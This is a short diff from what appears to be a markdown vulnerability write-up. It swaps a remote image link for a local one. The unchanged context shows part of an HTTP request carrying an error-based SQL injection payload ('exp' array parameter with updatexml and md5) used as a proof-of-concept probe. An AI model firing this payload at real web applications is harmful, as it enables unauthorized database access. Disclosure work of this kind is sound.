@@ -23,7 +23,7 @@ Accept-Encoding: gzip, deflate, br
 business_id[]=exp&business_id[]=+and+updatexml(1,concat(0x7e,md5(0x5c)),1)&groupid=1
 ```
 
-![image-20240823213038237](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202408232130305.png)
+![image-20240823213038237](images/oUm49202408232130305.png)
 
 
 
